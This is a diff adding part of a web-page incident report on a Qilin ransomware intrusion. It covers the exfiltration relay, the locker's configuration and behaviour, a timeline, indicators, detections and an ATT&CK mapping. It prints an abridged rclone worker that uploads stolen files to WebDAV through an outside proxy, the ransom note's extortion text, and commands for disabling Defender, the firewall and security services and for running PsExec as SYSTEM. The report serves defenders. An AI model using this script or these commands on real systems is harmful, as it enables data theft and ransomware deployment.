+                            <p className="ir-p">The threat actor built a relay that runs six rclone workers at once. Each worker reads files from a share over SMB and uploads them to a WebDAV server, and a supervisor script hands out the jobs.</p>
+                            <p className="ir-p">The filters limit the copy to files changed in the last five years (1,825 days), up to 50 MB, with one of 22 extensions. Those cover office documents, PDFs, text, e-mail messages, images, scanned TIFFs, Access databases, ZIPs, and two data types that belong to an application on the victim’s network. Executables, backups and disk images are skipped.</p>
+                            <CodeBlock language="Exfiltration worker (abridged; credentials and internal addresses removed)">{[
+                                'WID=$1',
+                                'export HTTP_PROXY=http://94.183.208[.]97:3128',
+                                'export HTTPS_PROXY=http://94.183.208[.]97:3128',
+                                'B64=$(cat "$BASE/b64")                    # WebDAV Basic credential, value not shown',
+                                'INCLUDES=(--include "*.doc" --include "*.pdf" ...)   # 22 extensions, some with upper-case variants',
+                                '',
+                                'while :; do',
+                                '  f=$(ls "$BASE"/queue/*.job | head -1)',
+                                '  [ -z "$f" ] && break',
+                                '  mv "$f" "$BASE/running/$n.$WID"',
+                                '  read -r SRC DST NAME < "$BASE/running/$n.$WID"',
+                                '  if rclone copy "$SRC" "$DST" \\',
+                                '      --header "Authorization: Basic $B64" \\',
+                                '      --transfers 8 --checkers 8 --buffer-size 64M \\',
+                                '      --max-age 1825d --max-size 50M --size-only \\',
+                                '      "${INCLUDES[@]}" --log-file "$BASE/logs/$n.log" --retries 2; then',
+                                '    mv "$BASE/running/$n.$WID" "$BASE/done/$n"',
+                                '  else',
+                                '    mv "$BASE/running/$n.$WID" "$BASE/failed/$n.$WID"',
+                                '  fi',
+                                'done',
+                            ].join('\n')}</CodeBlock>
+                            <p className="ir-p">A comment in the worker says it reads SMB locally over the VPN interface and uploads through an HTTP proxy that the comment calls the NL proxy. The upload credential is a Basic authorization header loaded from a file. It is in the files and not repeated here.</p>
+                            <p className="ir-p">I found no queue entries, job logs, destination listing or transfer statistics, so I treat the relay as staged. The ransom note claims data theft. The only victim data I found on the staging server is the backup image described under Collection.</p>
+                        </ReportSection>
+
+                        <ReportSection id="impact" title="Impact" icon="Lock">
+                            <p className="ir-p">The locker is a 32-bit Windows executable. The threat actor kept three copies of the same build. One is the plain file (4.9 MB), one is UPX-packed (2.2 MB) and one has a 1,600-byte code-signing blob appended. The signed copy is cut short in the saved files, so the signer cannot be read. The log format suggests a Rust build.</p>
+                            <p className="ir-p">The locker wants a password on the command line before it does anything, and every launch script supplies one. This could be an anti-analysis control, since a sandbox without the value sees nothing. The console output of one run is below.</p>
+                            <figure className="ir-figure">
+                                <CodeBlock language="Locker console output, one run" prefix="ir">{String.raw`16:24:57  [INFO] Checking password validity
+16:24:57  [INFO] Password is correct.
+16:24:57  [INFO|UAC] Current user is Admin
+16:24:57  [INFO|VM] Machine detected as physical
+16:24:57  [INFO] AESNI support detected! Using AES-CTR mode
+=== START EMBEDDED CONFIGURATION ===
+extension_black_list: [49 entries: themepack, nls, diapkg, msi, lnk, ...]
+extension_white_list: [26 entries: mdf, ldf, bak, vib, vbk, vbm, vrb, vmdk, ...]
+directory_black_list: [30 entries: windows, system volume information, intel, ...]
+process_black_list: [66 entries: vmms, vmwp, vmcompute, agntsvc, dbeng50, ...]
+win_services_black_list: [46 entries: vmms, mepocs, memtas, veeam, backup, ...]
+accounts: ["<domain administrator account and password, not shown>"]
+company_id: "<per-victim ID, not shown>"
+=== END EMBEDDED CONFIGURATION ===
+=== START COMMANDLINE CONFIGURATION ===
+encrypt_local_computer: true
+encrypt_mounted_shares: true
+encrypt_domain_area: false
+encrypt_network_area: false
+enable_sandbox_detection: true
+enable_autostart: true
+enable_process_killer: true
+enable_service_killer: true
+enable_vm_killer: true
+is_note: true
+is_destruct: true
+is_zeroing: false
+is_spreading: false
+=== END COMMANDLINE CONFIGURATION ===
+16:24:57  [INFO] Current execution context: SYSTEM
+16:24:57  [INFO] Set SeDebugPrivilege successfully.
+16:24:57  [INFO|MUTEX] Ownership of mutex taken successfully
+16:24:57  [INFO] Gone into background. You can close this console window now.`}</CodeBlock>
+                                <figcaption>Console output of one locker run, reconstructed from the saved log. Lists are abridged with their entry counts, and the account, password and per-victim ID are not shown.</figcaption>
+                            </figure>
+                            <p className="ir-p">The settings were fixed when the locker was built. They include the following.</p>
+                            <ul style={{paddingLeft:'20px',margin:'0'}}>
+                                <li className="ir-li">49 excluded extensions, covering executables, libraries, system and theme files</li>
+                                <li className="ir-li">30 excluded directories</li>
+                                <li className="ir-li">66 process names to stop</li>
+                                <li className="ir-li">46 service names to stop</li>
+                                <li className="ir-li">26 backup and database extensions</li>
+                                <li className="ir-li">a domain administrator account for reaching network shares</li>
+                                <li className="ir-li">the per-victim ID</li>
+                            </ul>
+                            <p className="ir-p">The process and service lists cover database engines, mail and office programs, backup agents and hypervisor services. The locker stops them so it can encrypt the files they hold open.</p>
+                            <p className="ir-p">Every deployment of the locker seen on the staging server was run with the domain and network options off, which means automatic spreading is off. The locker only encrypts the system it was deployed on and the shares mounted there, so the threat actor had to deploy it on each server. It runs as SYSTEM, takes the debug privilege, grabs a mutex so only one copy runs per host and detaches into the background. Its log shows it checked whether the machine was virtual, found it was physical, and chose AES in counter mode because the CPU supports AES-NI.</p>
+                            <p className="ir-p">On the backup server, the ransom note was written into 46 folders over about 14 minutes. About 2 minutes after the last note, 292 files in one share were renamed within 11 seconds, each keeping its name with a new extension. The extension and the note’s file name both carry the per-victim ID. User-profile listings from the same server show 40 more renamed files.</p>
+                            <figure className="ir-figure">
+                                <CodeBlock language="Encrypted share on the backup server" prefix="ir">{String.raw`Folder listing saved by the operator, one share on the backup server (names replaced)
+  name                                  size  time (victim host clock)
+  README-RECOVER-<id>.txt               1938  00:37:05
+  README-RECOVER-<id>.txt               1938  00:37:14
+  ... 43 more notes ...
+  README-RECOVER-<id>.txt               1938  00:50:47
+
+  <file name>.<id>                       910  00:53:08
+  <file name>.<id>                      4230  00:53:08
+  ... 289 more renamed files ...
+  <file name>.<id>                     20936  00:53:19`}</CodeBlock>
+                                <figcaption>One share on the backup server, from the listing the threat actor saved. Names and the per-victim ID are replaced.</figcaption>
+                            </figure>
+                            <p className="ir-p">The threat actor watched the encryption from the staging server with scripts that checked each server every few minutes. The first script used WMI with the NT hash, and three later ones used SMB with the administrator password. Each check reported whether the locker was running, how long it had been running, how much disk space was free and how many renamed files were in two watched folders.</p>
+                            <p className="ir-p">On the backup server the count of renamed files went from 161 to 445 in about an hour and a half, and the locker stopped about 2 hours 13 minutes after the first check. On the domain controller the count never went above 8, so I do not know how far the encryption got there.</p>
+                            <p className="ir-p">On the third day, the threat actor’s check scripts stopped getting any reply from the victim servers, all in the same minute, and never got one again. Some of the scripts used the NT hash and others the administrator password, and all of them failed together. The threat actor could have lost network access, either because the tunnel dropped or because the victim noticed and blocked them.</p>
+                            <figure className="ir-figure">
+                                <CodeBlock language="Check script output, UTC, abridged" prefix="ir">{String.raw`Log 1, locker running on host B
+09:59:17 |A free=blocks readmeF=1 encClosed=0 encDocs=0 |B pid=2972 cpu=256.078125 free=273227776 encA=161 encB=1
+10:35:11 |A free=blocks readmeF=1 encClosed=1 encDocs=0 |B pid=2972 cpu=319.890625 free=273113088 encA=276 encB=1
+11:10:17 |A free=blocks readmeF=1 encClosed=1 encDocs=0 |B pid=2972 cpu=377.125 free=273039360 encA=377 encB=1
+11:35:22 |A free=blocks readmeF=1 encClosed=1 encDocs=0 |B pid=2972 cpu=447.515625 free=272429056 encA=445 encB=1
+11:40:19 |A free=blocks readmeF=1 encClosed=1 encDocs=0 |B pid= cpu= free=272429056 encA=445 encB=1
+
+Log 2, about two days later: the last good check, then the first empty ones
+09:58:41 |A free=210080341 readmeF=1 encClosed=1 encDocs=8 encAdmin=3 |B pid= cpu= free=23609053184 encA=445 encB=1
+13:29:14 |A free=210033081 readmeF=1 encClosed=1 encDocs=8 encAdmin=3 |B 
+13:34:58 |A free= readmeF=0 encClosed=0 encDocs=0 encAdmin=0 |B 
+13:41:05 |A free= readmeF=0 encClosed=0 encDocs=0 encAdmin=0 |B 
+...
+07:10:56 |A free= readmeF=0 encClosed=0 encDocs=0 encAdmin=0 |B `}</CodeBlock>
+                                <figcaption>Output of the check scripts, abridged, from two logs. A is the domain controller and B the backup server. Empty values after free= and pid= mean the check returned nothing.</figcaption>
+                            </figure>
+                            <p className="ir-p">The ransom note is Qilin’s standard text, with the per-victim extension, portal address and login added at the end. Its claim about stolen data is below. The fourth item does not fit this victim’s data, so the note could be a reused template, and its list says nothing reliable about what was taken.</p>
+                            <CodeBlock language="Ransom note, data claim (abridged; per-victim extension, portal address and login not shown)">{String.raw`-- Compromising and sensitive data
+
+I have downloaded compromising and sensitive data from your system/network.
+Our group cooperates with the mass media.
+If you refuse to communicate with us and we do not come to an agreement,
+your data will be reviewed and published on our blog and on the media page.
+
+Data includes:
+- Employees personal data, CVs, DL , SSN.
+- Complete network map including credentials for local and remote services.
+- Financial information including clients data, bills, budgets, annual reports, bank statements.
+- Complete datagrams/schemas/drawings for manufacturing in solidworks format
+- And more...`}</CodeBlock>
+                            <p className="ir-p">On the third day, a text file with the ransom note, named after the third server, was saved on the staging server 13 minutes before the check scripts stopped getting replies. It holds the standard note. I cannot tell whether it came from that server, which would mean the locker ran there after all, or was copied under that name.</p>
+                        </ReportSection>
+
+                        <ReportSection id="timeline" title="Timeline" icon="Clock">
+                            <ReportTable compact headers={['When', 'What happened']} rows={[
+                                ['10 days before the test', 'Xray tunnel client starts on the staging server'],
+                                ['About 1 hour 25 minutes before the test', 'Build date of the locker'],
+                                ['The test', 'VPN client configured, followed by one short session'],
+                                ['About 2 hours after', 'Share inventory on the domain controller runs for 94 minutes'],
+                                ['About 9 hours after', 'Relay scripts written'],
+                                ['About 18 hours after', 'Kerberos ticket file saved, database attack scripts written, and eleven launch attempts on the third server over 26 minutes'],
+                                ['18 hours 15 minutes after', 'First check shows the locker already running on the domain controller'],
+                                ['About 19 hours after', 'Firewall and RDP scripts written'],
+                                ['20 hours 28 minutes after', 'Locker stops on the backup server, with 445 renamed files in the watched folder'],
+                                ['Almost a day after', 'Coercion attempts against a workstation start, and a 580 MB backup image appears on the staging server'],
+                                ['1 day 3 hours after', 'Another launch on the third server fails with file not found'],
+                                ['The third day', 'Ransom note text file saved on the staging server, and 13 minutes later the check scripts stop getting replies'],
+                                ['5 days 16 hours after', 'The staging server is still writing logs'],
+                            ]} />
+                        </ReportSection>
+
+                        <ReportSection id="indicators" title="Indicators" icon="AlertTriangle">
+                            <p className="ir-p"><B>Network (defanged)</B></p>
+                            <ReportTable compact headers={['Indicator', 'What it is']} rows={[
+                                ['<code class="ir-c">94.183.208[.]87</code>:443', 'Xray tunnel server on the staging server\'s outbound path'],
+                                ['<code class="ir-c">94.183.208[.]97</code>:3128', 'HTTP proxy used by the exfiltration relay'],
+                                ['<code class="ir-c">AS212743</code>', 'Eternity International Limited, announcing <code class="ir-c">94.183.208[.]0/24</code>'],
+                                ['<code class="ir-c">www[.]microsoft[.]com</code>', 'TLS server name the tunnel presents, with a Chrome fingerprint'],
+                                ['<code class="ir-c">ifconfig[.]me</code>:443', 'Address check sent through the tunnel'],
+                            ]} />
+                            <p className="ir-p"><B>Folders and files</B></p>
+                            <ReportTable compact headers={['Indicator', 'What it is']} rows={[
+                                ['<code class="ir-c">C:\\Windows\\System32\\win9</code><br><code class="ir-c">C:\\Windows\\Temp\\win9</code><br><code class="ir-c">C:\\ProgramData\\win9</code>', 'Working folders for the locker, launch scripts and output'],
+                                ['<code class="ir-c">agent1.exe</code>', 'The locker'],
+                                ['<code class="ir-c">a.exe</code>, <code class="ir-c">b.exe</code>, <code class="ir-c">c.exe</code>', 'Copies of the locker made from <code class="ir-c">a.bin</code>, <code class="ir-c">b.bin</code>, <code class="ir-c">c.bin</code>'],
+                                ['<code class="ir-c">PSEXEC64.EXE</code>', 'PsExec, kept in a <code class="ir-c">win9</code> folder'],
+                                ['<code class="ir-c">keep.bat</code>, <code class="ir-c">keep99.bat</code>', 'Watchdogs that restart the locker, logging to <code class="ir-c">keep.log</code>'],
+                                ['<code class="ir-c">boot&lt;n&gt;.bat</code>, <code class="ir-c">run&lt;n&gt;*.bat</code>, <code class="ir-c">test&lt;n&gt;.bat</code>', 'Launch scripts; each writes a text file next to it'],
+                                ['<code class="ir-c">oracle.txt</code>', 'Marker file with the text <code class="ir-c">ORACLE_OK</code>, from the database attack'],
+                                ['<code class="ir-c">README-RECOVER-&lt;id&gt;.txt</code>', 'Ransom note, written into 46 folders; the same ID is the extension of renamed files'],
+                            ]} />
+                            <p className="ir-p"><B>Commands and settings</B></p>
+                            <ReportTable compact headers={['Indicator', 'What it is']} rows={[
+                                ['<code class="ir-c">--no-zero --no-domain --no-network</code>', 'Locker options on every launch, with <code class="ir-c">--password &lt;value&gt;</code>'],
+                                ['<code class="ir-c">PSEXEC64.EXE -s -c -f</code>', 'PsExec copying and running the locker as SYSTEM'],
+                                ['<code class="ir-c">schtasks /create /RU SYSTEM /SC ONCE</code>', 'One-time task that runs the locker, followed by <code class="ir-c">schtasks /run</code>'],
+                                ['<code class="ir-c">ImagePath</code> set to <code class="ir-c">cmd.exe /c ...\\win9\\boot&lt;n&gt;.bat</code>', 'Service that starts the locker at boot'],
+                                ['<code class="ir-c">Start</code> set to 4 on <code class="ir-c">WRSVC</code> and <code class="ir-c">WRkrn</code>', 'Two endpoint security services disabled'],
+                                ['<code class="ir-c">DECLARE EXTERNAL FUNCTION</code> with <code class="ir-c">msvcrt</code>', 'Firebird attempt to run commands, using the default administrator account'],
+                            ]} />
+                            <p className="ir-p">No file hashes are published. The locker carries a per-victim ID, so its hash would point to the victim. I looked up the hash of every locker version on VirusTotal without uploading anything. All of them were first uploaded on the same day I found the staging server, so the victim could already have noticed the intrusion and reported it, or another analyst found the same staging server and uploaded the samples.</p>
+                        </ReportSection>
+
+                        <ReportSection id="detections" title="Detections" icon="Shield">
+                            <p className="ir-p">Every step after the VPN login used built-in Windows features or public tools, so ordinary logs expose it.</p>
+                            <ul style={{paddingLeft:'20px',margin:'0'}}>
+                                <li className="ir-li"><B>VPN test login.</B> A successful SSL-VPN login for an ordinary user account from a new external address that ends within a minute with almost no traffic. Source: FortiGate VPN event log.</li>
+                                <li className="ir-li"><B>Share enumeration and bulk copy.</B> One account listing many shares recursively over SMB for over an hour, or about eight parallel SMB reads of documents, PDFs and images from a VPN pool address. Source: Security 5145 on the file server, VPN pool flow data.</li>
+                                <li className="ir-li"><B>Defender tampering.</B> <C>Set-MpPreference</C> with <C>DisableRealtimeMonitoring</C> or <C>DisableBehaviorMonitoring</C>, and <C>Add-MpPreference -ExclusionProcess</C>. Source: Defender Operational 5001 and 5007, PowerShell 4104.</li>
+                                <li className="ir-li"><B>Firewall and Remote Desktop changes.</B> <C>netsh advfirewall set allprofiles state off</C>, <C>fDenyTSConnections</C> set to 0, a new inbound allow rule for 3389, the local administrator account re-enabled. Source: firewall log, Sysmon 1 and 13, Security 4722.</li>
+                                <li className="ir-li"><B>PsExec as SYSTEM.</B> The PSEXESVC service installed and an executable written to ADMIN$ on a server, or <C>psexec</C> with <C>-s -c</C>. Source: System 7045, Security 5145, Sysmon 1.</li>
+                                <li className="ir-li"><B>Service from a batch file.</B> A new auto-start service whose image path is <C>cmd.exe /c</C> plus a batch file in a System32 subfolder. Source: System 7045, Security 4697.</li>
+                                <li className="ir-li"><B>Security product disabled.</B> <C>reg.exe</C> setting Start to 4 on a security product’s service keys, followed by <C>sc stop</C> on the same services. Source: Sysmon 13, System 7036.</li>
+                                <li className="ir-li"><B>Scheduled task as SYSTEM.</B> <C>schtasks /create</C> with <C>/RU SYSTEM /SC ONCE</C> and a start time a few minutes away, run immediately. Source: Security 4698, TaskScheduler Operational.</li>
+                                <li className="ir-li"><B>Database command execution.</B> A client using the default administrator account, a database created in a temp folder, and <C>DECLARE EXTERNAL FUNCTION</C> bound to <C>msvcrt</C>. Source: Firebird server log, traffic to TCP 3050.</li>
+                                <li className="ir-li"><B>Authentication coercion.</B> EFSRPC and print-service RPC calls from a VPN pool address to a domain controller or workstation, followed by NTLM authentication to an unexpected host. Source: Security 5145 for named pipes, network sensor.</li>
+                                <li className="ir-li"><B>Locker execution.</B> A process whose command line has <C>--password</C> with <C>--no-zero --no-domain --no-network</C>, a <C>win9</C> folder under System32, ProgramData or Temp, and notes named <C>README-RECOVER-&lt;id&gt;.txt</C> across many folders. Source: Sysmon 1, EDR file events.</li>
+                                <li className="ir-li"><B>Checking for your own logs.</B> <C>Get-WinEvent</C> with an XPath filter on event 4624 and an <C>IpAddress</C> value, or a loop over six logs counting entries for one address. Source: PowerShell 4104, Sysmon 1.</li>
+                            </ul>
+                            <p className="ir-p">The two operator addresses are only contacted from the staging server, so blocking them protects nobody.</p>
+                        </ReportSection>
+
+                        <ReportSection id="appendix-attack" title="MITRE ATT&amp;CK" icon="Crosshair">
+                            <ReportTable compact headers={['Tactic', 'ID', 'Technique', 'Evidence']} rows={[
+                                ['Initial Access', 'T1133', 'External Remote Services', 'FortiGate SSL-VPN login, client log'],
+                                ['Initial Access', 'T1078', 'Valid Accounts', 'Ordinary VPN account, domain administrator credentials'],
+                                ['Execution', 'T1569.002', 'Service Execution', 'PsExec launch scripts (use on the domain controller is possible, not shown)'],
+                                ['Execution', 'T1053.005', 'Scheduled Task', 'One-time task running as SYSTEM (in scripts)'],
+                                ['Persistence', 'T1543.003', 'Windows Service', 'Auto-start service running a batch file'],
+                                ['Persistence', 'T1098', 'Account Manipulation', 'Local administrator enabled, new password'],
+                                ['Defense Impairment', 'T1685', 'Disable or Modify Tools', 'Defender settings, security service keys set to disabled'],
+                                ['Defense Impairment', 'T1686.003', 'Disable or Modify System Firewall: Windows Host Firewall', 'Firewall off for all profiles'],
+                                ['Credential Access', 'T1187', 'Forced Authentication', 'PetitPotam and RPC coercion (failed)'],
+                                ['Discovery', 'T1135', 'Network Share Discovery', 'Inventory of 11 shares'],
+                                ['Discovery', 'T1046', 'Network Service Discovery', 'Port scan of the workstation'],
+                                ['Discovery', 'T1654', 'Log Enumeration', 'Searches for the threat actor’s own address in six logs'],
+                                ['Lateral Movement', 'T1021.002', 'SMB/Windows Admin Shares', 'PsExec copy, SMB drive-share reads'],
+                                ['Lateral Movement', 'T1550.002', 'Pass the Hash', 'WMI monitor authenticated with the NT hash'],
+                                ['Lateral Movement', 'T1021.001', 'Remote Desktop Protocol', 'RDP enabled (use not shown)'],
+                                ['Collection', 'T1039', 'Data from Network Shared Drive', 'Backup image on the staging server, relay reads'],
+                                ['Command and Control', 'T1090', 'Proxy', 'HTTP proxy, Xray tunnel configuration'],
+                                ['Exfiltration', 'T1567', 'Exfiltration Over Web Service', 'WebDAV copy through the proxy (staged)'],
+                                ['Privilege Escalation', 'T1210', 'Exploitation of Remote Services', 'Firebird external-function attempt (staged)'],
+                                ['Impact', 'T1489', 'Service Stop', 'Locker process and service killers'],
+                                ['Impact', 'T1486', 'Data Encrypted for Impact', 'Renamed files and ransom notes on the backup server'],
+                            ]} />
+                        </ReportSection>
+
+                        <ReportSection id="scope" title="Scope" icon="AlertOctagon">
+                            <ul style={{paddingLeft:'20px',margin:'0'}}>
+                                <li className="ir-li">Read-only analysis of files from the threat actor’s staging server. Nothing was executed, nothing was submitted to a public scanner, and the operator addresses were never contacted. Ownership comes from the RIPE registry and public routing data. Some large files were only partly available and support only the claims that say so.</li>
+                                <li className="ir-li">Secrets in the files (passwords, the NT hash, tunnel keys, the per-victim ID and the victim portal login) are present and not reproduced. Victim data appears only as counts.</li>
+                                <li className="ir-li">Not established: how the VPN password and administrator credentials were obtained, how the locker was started on the domain controller, where any stolen data went, how far encryption spread on the domain controller, whether the locker ran on the third server, the signer of the appended code-signing blob, and which endpoint product blocked execution.</li>
+                                <li className="ir-li">Time: the monitoring logs and file times on the staging server are UTC, its inventory log is in local time, and the victim hosts’ time zone is unknown. Relative times compare events measured by the same clock.</li>
+                            </ul>
+                        </ReportSection>
+
+                        <div className="soc-ft">
+                            <a href="#" style={{color:'var(--soc-ink3)',textDecoration:'none',marginRight:'16px'}}>↑ Back to top</a>
+                            <a href="/reports/" style={{color:'var(--soc-ink3)',textDecoration:'none'}}>← All Reports</a>
+                            <span style={{margin:'0 16px',color:'var(--soc-line2)'}}>|</span>
+                            SOC · REPORTS · CHICKEN0248
+                        </div>
+
+                    </main>
+                </div>
+            );
+        };
+
+        ReactDOM.createRoot(document.getElementById('root')).render(<App />);
+    </script>
+</body>
+</html>
